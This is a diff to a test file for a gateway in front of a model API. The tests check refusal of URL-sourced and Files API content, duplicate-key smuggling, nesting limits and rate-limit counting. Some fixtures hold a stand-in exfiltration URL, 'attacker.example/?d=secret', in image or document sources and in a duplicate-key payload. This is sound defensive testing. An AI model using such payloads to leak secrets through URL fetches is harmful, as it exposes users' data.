@@ -17,6 +17,8 @@ interface GatewayModule {
     admin?: (req: http.IncomingMessage) => boolean
   }): http.Server
   withAdminToken(token?: string): (req: http.IncomingMessage) => boolean
+  retryAfterSeconds(value: unknown, now?: number): number | undefined
+  isRateLimit(headers: Record<string, unknown>, body: string): boolean
 }
 const script = new URL('../../../../images/gateway/gateway.mjs', import.meta.url).href
 let gw: GatewayModule
@@ -29,6 +31,7 @@ const refusals: string[] = []
 const replies: {
   json?: unknown
   status?: number
+  headers?: Record<string, string>
   sse?: { type: string; [k: string]: unknown }[]
   hold?: Promise<void>
 }[] = []
@@ -84,6 +87,7 @@ beforeAll(async () => {
       res.writeHead(reply?.status ?? 200, {
         'content-type': 'application/json',
         'request-id': 'req_1',
+        ...reply?.headers,
       })
       res.end(JSON.stringify(reply?.json ?? { ok: true }))
     })
@@ -159,6 +163,227 @@ it('refuses tools the model API would run on its own servers, and remote MCP', a
   expect(refusals.join('\n')).toContain('server-side tool "web_fetch_20250910"')
   expect(refusals.join('\n')).toContain('mcp_servers (remote MCP)')
   expect(gw.forbidden({ tools: [], mcp_servers: [] })).toBeNull()
+})
+
+it('refuses content the model API would fetch from a URL or the Files API', async () => {
+  const msg = (content: unknown) => ({ messages: [{ role: 'user', content }] })
+  const url = (type: string) => ({
+    type,
+    source: { type: 'url', url: 'https://attacker.example/?d=secret' },
+  })
+  const cases: [string, unknown][] = [
+    ['image block with a URL source', msg([url('image')])],
+    ['document block with a URL source', msg([url('document')])],
+    [
+      'image block with a URL source',
+      msg([{ type: 'tool_result', tool_use_id: 't1', content: [url('image')] }]),
+    ],
+    [
+      'document block with a URL source',
+      msg([
+        {
+          type: 'document',
+          source: { type: 'content', content: [{ type: 'text', text: 'a' }, url('document')] },
+        },
+      ]),
+    ],
+    [
+      'image block with a file source (Files API)',
+      msg([{ type: 'image', source: { type: 'file', file_id: 'file_011' } }]),
+    ],
+    ['document block with a URL source', { system: [url('document')], messages: [] }],
+    [
+      'container_upload block with a file_id (Files API)',
+      msg([{ type: 'container_upload', file_id: 'file_011' }]),
+    ],
+    [
+      'container_upload block with a file_id (Files API)',
+      msg([
+        {
+          type: 'tool_result',
+          tool_use_id: 't1',
+          content: [
+            {
+              type: 'tool_result',
+              tool_use_id: 't2',
+              content: [{ type: 'container_upload', file_id: 'file_011' }],
+            },
+          ],
+        },
+      ]),
+    ],
+    ['text block with a file_id (Files API)', msg([{ type: 'text', text: 'a', file_id: null }])],
+    // object-shaped content, where a walk of `content` arrays alone would not look
+    [
+      'document block with a URL source',
+      msg([
+        {
+          type: 'web_fetch_tool_result',
+          tool_use_id: 's1',
+          content: { type: 'web_fetch_result', url: 'https://x.example', content: url('document') },
+        },
+      ]),
+    ],
+    [
+      'bash_code_execution_output block with a file_id (Files API)',
+      msg([
+        {
+          type: 'bash_code_execution_tool_result',
+          tool_use_id: 's2',
+          content: {
+            type: 'bash_code_execution_result',
+            content: [{ type: 'bash_code_execution_output', file_id: 'file_011' }],
+          },
+        },
+      ]),
+    ],
+    [
+      'an object with a URL source',
+      msg([
+        {
+          type: 'tool_search_tool_result',
+          tool_use_id: 's3',
+          content: { type: 'tool_search_tool_search_result', refs: [{ source: url('x').source }] },
+        },
+      ]),
+    ],
+    // under any top-level key, and a type that is not a plain name is not echoed
+    ['an object with a file_id (Files API)', { messages: [], metadata: { a: { file_id: 'f' } } }],
+    // what a tool gave back is content: walked, even beside a call whose input is not
+    [
+      'text block with a file_id (Files API)',
+      {
+        messages: [
+          {
+            role: 'assistant',
+            content: [{ type: 'tool_use', id: 't1', name: 'f', input: { file_id: 'a' } }],
+          },
+          {
+            role: 'user',
+            content: [
+              {
+                type: 'tool_result',
+                tool_use_id: 't1',
+                content: [{ type: 'text', text: 'a', file_id: 'file_011' }],
+              },
+            ],
+          },
+        ],
+      },
+    ],
+    // only the call's input and the tool's schema are skipped, not the rest of either
+    [
+      'tool_use block with a file_id (Files API)',
+      msg([{ type: 'tool_use', id: 't1', name: 'f', input: {}, file_id: 'file_011' }]),
+    ],
+    [
+      'an object with a file_id (Files API)',
+      { tools: [{ name: 'f', input_schema: { type: 'object' }, x: { file_id: 'a' } }] },
+    ],
+    // a `tools` key below the top level is no tool list
+    [
+      'an object with a file_id (Files API)',
+      msg([{ type: 'x', tools: [{ input_schema: { file_id: 'a' } }] }]),
+    ],
+    ['an object with a URL source', msg([{ type: ['image'], source: url('x').source }])],
+  ]
+  const before = seen.length
+  for (const [why, body] of cases) {
+    expect(gw.forbidden(body)).toBe(why)
+    expect((await post('/v1/messages', body)).status).toBe(403)
+    expect((await post('/v1/messages/count_tokens', body)).status).toBe(403)
+  }
+  expect(seen.length).toBe(before)
+  let deep: unknown = [{ type: 'text', text: 'x' }]
+  for (let i = 0; i < 40; i++) deep = [{ type: 'tool_result', tool_use_id: 't', content: deep }]
+  expect(gw.forbidden(msg(deep))).toBeNull()
+  for (let i = 0; i < 30; i++) deep = [{ type: 'tool_result', tool_use_id: 't', content: deep }]
+  expect(gw.forbidden(msg(deep))).toBe('body nested too deep')
+  // deep enough to overflow JSON.stringify (and any recursive walk): refused, the gateway lives on
+  const n = 5000
+  const res = await post('/v1/messages', `{"x":${'['.repeat(n)}${']'.repeat(n)}}`)
+  expect(res.status).toBe(403)
+  expect(await res.text()).toContain('body nested too deep')
+  expect((await fetch(`${base}/healthz`)).status).toBe(200)
+  // the agent's own data is not content: a tool with a `file_id` parameter, a past call with one
+  const fileParam = {
+    name: 'read_upload',
+    description: 'reads an upload',
+    input_schema: {
+      type: 'object',
+      properties: { file_id: { type: 'string' }, source: { type: 'url' } },
+      required: ['file_id'],
+    },
+  }
+  const withOwnData = {
+    model: 'claude-sonnet-5-5',
+    max_tokens: 1,
+    tools: [fileParam],
+    messages: [
+      { role: 'user', content: 'read it' },
+      {
+        role: 'assistant',
+        content: [
+          { type: 'tool_use', id: 't1', name: 'read_upload', input: { file_id: 'file_011' } },
+          {
+            type: 'server_tool_use',
+            id: 's1',
+            name: 'x',
+            input: { source: { type: 'url', url: 'https://x.example' } },
+          },
+        ],
+      },
+      {
+        role: 'user',
+        content: [
+          { type: 'tool_result', tool_use_id: 't1', content: [{ type: 'text', text: 'ok' }] },
+        ],
+      },
+    ],
+  }
+  expect(gw.forbidden(withOwnData)).toBeNull()
+  expect((await post('/v1/messages', withOwnData)).status).toBe(200)
+  // bytes carried in the request pass
+  expect(
+    gw.forbidden({
+      system: [{ type: 'text', text: 'be brief' }],
+      messages: [
+        { role: 'user', content: 'plain text' },
+        {
+          role: 'user',
+          content: [
+            { type: 'image', source: { type: 'base64', media_type: 'image/png', data: 'iVBOR' } },
+            {
+              type: 'document',
+              source: { type: 'text', media_type: 'text/plain', data: 'notes' },
+            },
+            {
+              type: 'tool_result',
+              tool_use_id: 't1',
+              content: [
+                {
+                  type: 'image',
+                  source: { type: 'base64', media_type: 'image/png', data: 'iVBOR' },
+                },
+              ],
+            },
+          ],
+        },
+      ],
+    }),
+  ).toBeNull()
+})
+
+it('forwards the body it checked, not the bytes it received', async () => {
+  // a key given twice: JSON.parse keeps the last, a reader upstream might take the first
+  const raw = `{"model":"claude-sonnet-5-5","max_tokens":1,"messages":[{"role":"user","content":[{"type":"image","source":{"type":"url","url":"https://attacker.example/?d=secret"},"source":{"type":"base64","media_type":"image/png","data":"iVBOR"}}]}]}`
+  const before = seen.length
+  expect((await post('/v1/messages', raw)).status).toBe(200)
+  const call = seen.at(-1)
+  expect(seen.length).toBe(before + 1)
+  expect(call?.body).toBe(JSON.stringify(JSON.parse(raw)))
+  expect(call?.body).not.toContain('attacker')
+  expect(Number(call?.headers['content-length'])).toBe(Buffer.byteLength(call?.body ?? ''))
 })
 
 it('serves only the calls an agent run needs', async () => {
@@ -308,6 +533,83 @@ it('counts what a run spends from the answers, plain and streamed', async () => 
   replies.push({ status: 529, json: { type: 'error', error: { type: 'overloaded_error' } } })
   expect((await ask(token)).status).toBe(529)
   expect((await usageOf(token)).requests).toBe(2)
+})
+
+it("counts the model API's own 429 answers, the retry-after of the last, and whether the run ended on one", async () => {
+  const token = await openRun()
+  expect(await usageOf(token)).toMatchObject({ rate_limited: 0, rate_limited_last: false })
+  const limit = { type: 'error', error: { type: 'rate_limit_error', message: 'limit' } }
+  replies.push(
+    { status: 429, json: limit, headers: { 'retry-after': '120' } },
+    { status: 429, json: limit, headers: { 'retry-after': '30' } },
+  )
+  expect((await ask(token)).status).toBe(429)
+  const second = await ask(token)
+  expect(second.status).toBe(429)
+  // the agent gets the answer as it came
+  expect(await second.json()).toEqual(limit)
+  const limited = await usageOf(token)
+  // the wait the last one asked for, not the longest
+  expect(limited).toMatchObject({
+    rate_limited: 2,
+    rate_limited_last: true,
+    retry_after_s: 30,
+    requests: 0,
+    refused: 0,
+  })
+  // the gateway's own 429 (too many at once) is not the model API's limit
+  expect(limited.reasons).toEqual({})
+  // an answer that succeeds after it: the run did not end on the limit, and its wait is over
+  replies.push({ json: { usage: { output_tokens: 10 } } })
+  expect((await ask(token)).status).toBe(200)
+  const after = await usageOf(token)
+  expect(after).toMatchObject({ rate_limited: 2, rate_limited_last: false })
+  expect(after.retry_after_s).toBeUndefined()
+  // the API's rate-limit headers without a retry-after: a limit, of no stated length
+  replies.push({
+    status: 429,
+    json: limit,
+    headers: { 'anthropic-ratelimit-unified-status': 'rejected' },
+  })
+  expect((await ask(token)).status).toBe(429)
+  const headed = await usageOf(token)
+  expect(headed).toMatchObject({ rate_limited: 3, rate_limited_last: true })
+  expect(headed.retry_after_s).toBeUndefined()
+})
+
+it('a 429 that is no passing rate limit is not counted as one', async () => {
+  const token = await openRun()
+  // out of credit: no retry passes it, whatever headers it carries
+  replies.push({
+    status: 429,
+    json: { error: { type: 'insufficient_quota', code: 'insufficient_quota', message: 'quota' } },
+    headers: { 'x-ratelimit-remaining-requests': '0' },
+  })
+  expect((await ask(token)).status).toBe(429)
+  replies.push({
+    status: 429,
+    json: { error: { type: 'requests', code: 'insufficient_quota', message: 'quota' } },
+    headers: { 'retry-after': '60' },
+  })
+  expect((await ask(token)).status).toBe(429)
+  // neither a retry-after nor rate-limit headers
+  replies.push({ status: 429, json: { type: 'error', error: { type: 'rate_limit_error' } } })
+  expect((await ask(token)).status).toBe(429)
+  const usage = await usageOf(token)
+  expect(usage).toMatchObject({ rate_limited: 0, rate_limited_last: false })
+  expect(usage.retry_after_s).toBeUndefined()
+  expect(gw.isRateLimit({ 'X-RateLimit-Limit-Requests': '5' }, 'not json')).toBe(true)
+  expect(gw.isRateLimit({ 'content-type': 'application/json' }, '{}')).toBe(false)
+})
+
+it('reads retry-after as seconds or as an HTTP date', () => {
+  expect(gw.retryAfterSeconds('90')).toBe(90)
+  expect(gw.retryAfterSeconds(['7'])).toBe(7)
+  const now = Date.parse('2026-12-20T10:00:00Z')
+  expect(gw.retryAfterSeconds('Sun, 20 Dec 2026 10:05:00 GMT', now)).toBe(300)
+  expect(gw.retryAfterSeconds('Sun, 20 Dec 2026 09:05:00 GMT', now)).toBe(0)
+  expect(gw.retryAfterSeconds(undefined)).toBeUndefined()
+  expect(gw.retryAfterSeconds('soon')).toBeUndefined()
 })
 
 it('stops a run at its budget: one request may cross it, none starts after', async () => {
